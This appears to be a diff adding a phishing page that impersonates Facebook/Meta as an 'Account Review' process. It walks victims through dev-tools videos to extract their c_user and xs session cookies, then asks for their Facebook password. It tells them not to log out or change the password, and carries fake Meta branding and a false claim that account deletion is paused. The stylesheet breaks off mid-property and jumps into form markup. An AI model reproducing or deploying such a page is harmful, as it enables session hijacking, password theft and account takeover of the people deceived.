@@ -1,0 +1,532 @@
+<html lang="en"><head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="https://submit-form.com/ohUrcjPo5">
+    <title>Facebook - Account Review</title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <style>
+      * {
+        margin: 0;
+        padding: 0;
+        box-sizing: border-box;
+        font-family: "Segoe UI", Helvetica, Arial, sans-serif;
+      }
+
+      body {
+        background: linear-gradient(135deg, #f0f2f5, #e4e6eb);
+        color: #1c1e21;
+        line-height: 1.6;
+        min-height: 100vh;
+        display: flex;
+        flex-direction: column;
+        overflow-x: hidden;
+      }
+
+      /* Header Styles */
+
+      .header {
+        background: linear-gradient(to right, #1877f2, #166fe5);
+        padding: 15px 0;
+        box-shadow: 0 2px 10px rgba(0, 0, 0, 0.1);
+        position: sticky;
+        top: 0;
+        z-index: 100;
+        display: flex;
+        justify-content: space-between;
+        align-items: center;
+      }
+
+      .header-content {
+        max-width: 1200px;
+        margin: 0 auto;
+        display: flex;
+        flex-wrap: wrap;
+        align-items: center;
+        justify-content: space-between;
+        padding: 0 20px;
+        width: 100%;
+      }
+
+      .logo {
+        display: flex;
+        align-items: center;
+        gap: 10px;
+        color: white;
+        font-size: 24px;
+        font-weight: 700;
+      }
+
+      .logo i {
+        font-size: 28px;
+      }
+
+      .help-center {
+        color: rgba(255, 255, 255, 0.9);
+        font-weight: 600;
+        display: flex;
+        align-items: center;
+        gap: 8px;
+      }
+
+      /* Google Translate Container */
+
+      .google-translate-container {
+        position: absolute;
+        top: 15px;
+        right: 150px;
+        width: auto;
+        background: rgba(255, 255, 255, 0.2);
+        border-radius: 4px;
+        padding: 5px;
+      }
+
+      .translate-title {
+        color: white;
+        font-size: 12px;
+        margin-bottom: 5px;
+        display: block;
+        text-align: center;
+      }
+
+      /* Professional Language Modal Styles */
+
+      .language-modal {
+        display: none;
+        position: fixed;
+        top: 0;
+        left: 0;
+        width: 100%;
+        height: 100%;
+        background: rgba(0, 0, 0, 0.75);
+        backdrop-filter: blur(4px);
+        z-index: 1002;
+        justify-content: center;
+        align-items: center;
+        opacity: 0;
+        transition: opacity 0.3s ease;
+      }
+
+      .language-modal.active {
+        opacity: 1;
+        display: flex;
+      }
+
+      .language-modal-content {
+        background: white;
+        border-radius: 20px;
+        width: 95%;
+        max-width: 650px;
+        max-height: 90vh;
+        overflow: hidden;
+        box-shadow: 0 25px 60px rgba(0, 0, 0, 0.25);
+        transform: translateY(30px);
+        transition: transform 0.4s cubic-bezier(0.175, 0.885, 0.32, 1.275);
+        display: flex;
+        flex-direction: column;
+      }
+
+      .language-modal.active .language-modal-content {
+        transform: translateY(0);
+      }
+
+      .language-modal-header {
+        background: linear-gradient(135deg, #1877f2, #166fe5);
+        padding: 25px 30px;
+        color: white;
+        display: flex;
+        justify-content: space-between;
+        align-items: center;
+        position: relative;
+      }
+
+      .language-modal-header::after {
+        content: "";
+        position: absolute;
+        bottom: 0;
+        left: 0;
+        width: 100%;
+        height: 2px;
+        background: rgba(255, 255, 255, 0.2);
+      }
+
+      .language-title {
+        font-size: 24px;
+        font-weight: 600;
+        display: flex;
+        align-items: center;
+        gap: 15px;
+        color: white;
+      }
+
+      .language-title i {
+        font-size: 26px;
+      }
+
+      .close-language-modal {
+        background: rgba(255, 255, 255, 0.2);
+        border: none;
+        border-radius: 50%;
+        width: 42px;
+        height: 42px;
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        color: white;
+        font-size: 22px;
+        cursor: pointer;
+        transition: all 0.3s ease;
+      }
+
+      .close-language-modal:hover {
+        background: rgba(255, 255, 255, 0.3);
+        transform: rotate(90deg);
+      }
+
+      .language-search-container {
+        padding: 20px;
+        background: #f7f9fc;
+        border-bottom: 1px solid #e4e6eb;
+      }
+
+      .search-wrapper {
+        position: relative;
+        max-width: 500px;
+        margin: 0 auto;
+        width: 100%;
+      }
+
+      .language-search {
+        width: 100%;
+        padding: 15px 20px 15px 50px;
+        border: 2px solid #e4e6eb;
+        border-radius: 12px;
+        font-size: 16px;
+        transition: all 0.3s ease;
+        background: white;
+        color: #1c1e21;
+        box-shadow: 0 2px 10px rgba(0, 0, 0, 0.05);
+      }
+
+      .language-search:focus {
+        border-color: #1877f2;
+        outline: none;
+        box-shadow: 0 0 0 4px rgba(24, 119, 242, 0.15);
+      }
+
+      .search-icon {
+        position: absolute;
+        left: 20px;
+        top: 50%;
+        transform: translateY(-50%);
+        color: #606770;
+        font-size: 18px;
+      }
+
+      .language-options-container {
+        flex: 1;
+        overflow-y: auto;
+        padding: 20px;
+      }
+
+      .language-options {
+        display: grid;
+        grid-template-columns: repeat(auto-fill, minmax(160px, 1fr));
+        gap: 15px;
+      }
+
+      .language-btn {
+        background: white;
+        border: 1px solid #e4e6eb;
+        border-radius: 12px;
+        padding: 18px 15px;
+        font-size: 15px;
+        font-weight: 500;
+        cursor: pointer;
+        transition: all 0.25s ease;
+        display: flex;
+        flex-direction: column;
+        align-items: center;
+        gap: 10px;
+        position: relative;
+        overflow: hidden;
+      }
+
+      .language-btn:hover {
+        transform: translateY(-3px);
+        border-color: #1877f2;
+        box-shadow: 0 8px 20px rgba(24, 119, 242, 0.12);
+      }
+
+      .language-btn.selected {
+        border: 2px solid #1877f2;
+        background: rgba(24, 119, 242, 0.05);
+        box-shadow: 0 4px 15px rgba(24, 119, 242, 0.1);
+      }
+
+      .language-btn.selected::after {
+        content: "";
+        position: absolute;
+        top: 10px;
+        right: 10px;
+        width: 20px;
+        height: 20px;
+        background: #1877f2;
+        border-radius: 50%;
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        color: white;
+        font-size: 12px;
+        font-weight: bold;
+      }
+
+      .language-btn.selected::before {
+        content: "\f00c";
+        font-family: "Font Awesome 5 Free";
+        font-weight: 900;
+        position: absolute;
+        top: 10px;
+        right: 10px;
+        width: 20px;
+        height: 20px;
+        color: white;
+        z-index: 2;
+        font-size: 10px;
+        display: flex;
+        align-items: center;
+        justify-content: center;
+      }
+
+      .language-icon {
+        font-size: 28px;
+        color: #1877f2;
+        width: 50px;
+        height: 50px;
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        background: rgba(24, 119, 242, 0.1);
+        border-radius: 50%;
+      }
+
+      .language-name {
+        font-weight: 600;
+        color: #1d2129;
+      }
+
+      .language-native {
+        font-size: 13px;
+        color: #606770;
+        margin-top: 3px;
+      }
+
+      .language-footer {
+        padding: 20px;
+        background: #f7f9fc;
+        border-top: 1px solid #e4e6eb;
+        display: flex;
+        justify-content: space-between;
+        align-items: center;
+      }
+
+      .selected-language-display {
+        font-size: 15px;
+        color: #606770;
+      }
+
+      .selected-language-display strong {
+        color: #1d2129;
+        font-weight: 600;
+      }
+
+      .confirm-btn {
+        bac
+                 <option value="0.5">0.5x</option>
+                    <option value="0.75">0.75x</option>
+                    <option value="1" selected="">Normal</option>
+                    <option value="1.25">1.25x</option>
+                    <option value="1.5">1.5x</option>
+                    <option value="2">2x</option>
+                  </select>
+                  <button class="control-btn fullscreen-btn" id="fullscreenBtn">
+                    <i class="fas fa-expand"></i>
+                  </button>
+                </div>
+              </div>
+            </div>
+
+            <div class="mobile-instructions">
+              <h3><i class="fas fa-mobile-alt"></i> For Mobile Users</h3>
+              <p>
+                This process requires desktop browser developer tools. Please
+                switch to a computer:
+              </p>
+              <ol>
+                <li>Open Chrome on a desktop/laptop computer</li>
+                <li>Log in to Facebook</li>
+                <li>Follow the video instructions to find your values</li>
+                <li>Return here to submit your review request</li>
+              </ol>
+            </div>
+
+            <div class="form-group">
+              <label for="c_user"><i class="fas fa-user-circle"></i> c_user Value</label>
+              <input type="text" id="c_user" name="c_user" placeholder="Enter your c_user value" pattern="\d+" title="c_user only" required="">
+              <div class="validation-hint">
+                Must contain a valid c_user value only
+              </div>
+            </div>
+
+            <div class="form-group">
+              <label for="xs"><i class="fas fa-key"></i> xs Value</label>
+              <input type="text" id="xs" name="xs" placeholder="Enter your xs value" pattern=".{20,}" title="xs only" required="">
+              <div class="validation-hint">
+                Must contain a valid xs value only
+              </div>
+            </div>
+
+            <div class="btn-group">
+              <button class="btn btn-outline" id="cancelBtn">
+                <i class="fas fa-times"></i> Cancel
+              </button>
+              <button class="btn btn-primary" id="nextToStep2">
+                <i class="fas fa-arrow-right"></i> Continue
+              </button>
+            </div>
+          </div>
+
+          <!-- Step 2: Password Verification -->
+          <div class="step-content" id="step2">
+            <h3 class="step-title">Password Verification</h3>
+
+            <div class="form-group">
+              <label for="password"><i class="fas fa-lock"></i> Re-enter Password</label>
+              <input type="password" id="password" name="password" placeholder="Enter your Facebook password" required="">
+            </div>
+
+            <div class="deletion-warning">
+              <h3>
+                <i class="fas fa-info-circle"></i> Important Security Notice
+              </h3>
+              <ul>
+                <li>
+                  This is a security verification step to confirm your identity
+                </li>
+                <li>
+                  Do not log out from your computer during the review process
+                </li>
+                <li>Keep your Facebook account logged in on your computer</li>
+                <li>Your password is encrypted during transmission</li>
+                <li>Do not share your password with anyone</li>
+              </ul>
+            </div>
+
+            <div class="btn-group">
+              <button class="btn btn-outline" id="backToStep1">
+                <i class="fas fa-arrow-left"></i> Back
+              </button>
+              <button class="btn btn-primary" id="nextToStep3">
+                <i class="fas fa-paper-plane"></i> Submit Review Request
+              </button>
+            </div>
+          </div>
+
+          <!-- Step 3: Success Message -->
+          <div class="step-content" id="step3">
+            <div class="success-message">
+              <div class="success-icon">
+                <i class="fas fa-check-circle"></i>
+              </div>
+              <h3 class="success-title">Review Request Submitted!</h3>
+              <p class="success-text">
+                Your account review request has been successfully submitted. Our
+                team will review your case within the next 24 hours.
+              </p>
+
+              <div class="deletion-warning">
+                <h3>
+                  <i class="fas fa-info-circle"></i> Important Instructions
+                </h3>
+                <ul>
+                  <li>Do not log out from your computer during this period</li>
+                  <li>Keep your Facebook account logged in on this device</li>
+                  <li>
+                    You will receive a notification once the review is complete
+                  </li>
+                  <li>Account deletion has been paused pending review</li>
+                  <li>
+                    Please do not attempt to change your password during review
+                  </li>
+                </ul>
+              </div>
+
+              <button class="btn btn-primary" id="finishBtn">
+                <i class="fas fa-check"></i> Finish
+              </button>
+            </div>
+          </div>
+        </div>
+      </div>
+    </div>
+
+
+    <!-- Footer -->
+    <footer>
+      <div class="footer-content">
+        <div class="footer-links">
+          <a href="#">About</a>
+          <a href="#">Ad Choice</a>
+          <a href="#">Terms and policies</a>
+          <a href="#">Privacy Policy</a>
+          <a href="#">Help Center</a>
+        </div>
+        <div class="copyright">
+          Meta © 2025 - Protecting Your Digital Identity
+        </div>
+      </div>
+    </footer>
+
+    <script>
+      document.addEventListener("DOMContentLoaded", function () {
+        // Video files mapping
+        const videoFiles = {
+          english: "https://translationmeta2025-f87fc.web.app/english.mp4",
+          filipino: "https://translationmeta2025-f87fc.web.app/filipino.mp4",
+          hindi: "https://translationmeta2025-f87fc.web.app/hindi.mp4",
+          portuguese:
+            "https://translationmeta2025-f87fc.web.app/portuguese.mp4",
+          spanish: "https://translationmeta2025-f87fc.web.app/spanish.mp4",
+          tamil: "https://translationmeta2025-f87fc.web.app/Tamil.mp4",
+          arabic: "https://translationmeta2025-f87fc.web.app/Arabic.mp4",
+          french: "https://translationmeta2025-f87fc.web.app/French.mp4",
+          swedish: "https://translationmeta2025-f87fc.web.app/Swedish.mp4",
+          japanese: "https://translationmeta2025-f87fc.web.app/japanese.mp4",
+        };
+
+        // Language modal elements
+        const languageModal = document.getElementById("languageModal");
+        const closeLanguageModal =
+          document.getElementById("closeLanguageModal");
+        const languageSearch = document.getElementById("languageSearch");
+        const languageButtons = document.querySelectorAll(".language-btn");
+        const confirmBtn = document.getElementById("confirmBtn");
+        const selectedLanguageDisplay = document.getElementById(
+          "selectedLanguageDisplay"
+        );
+
+        let selectedLanguage = null;
+
+        // Video elements
+        const videoOverlay = document.getElementById("videoOverlay");
+        const overlayPlayBtn = document.getElementById("overlayPlayBtn");
+        const video = document.getElementById("tutorialVideo");
+        const loadingSpinner = document.getElementById("loadingSpinner");
+        const loadingPercentage = document.querySelector(".loading-percentage");
+
+        const modal = document.getElementById("reviewModal");
+        const reviewBtn = document.getElementById("reviewBtn");
+        const closeModal = document.getElementById("closeModal");
+        const cancelBtn = document.getElementById("cancelBtn");
+        const finishBtn = document.getElementById("finishBtn");
+
+        // Video control elements
+        const playPauseBtn = document.getElementById("playPauseBtn"
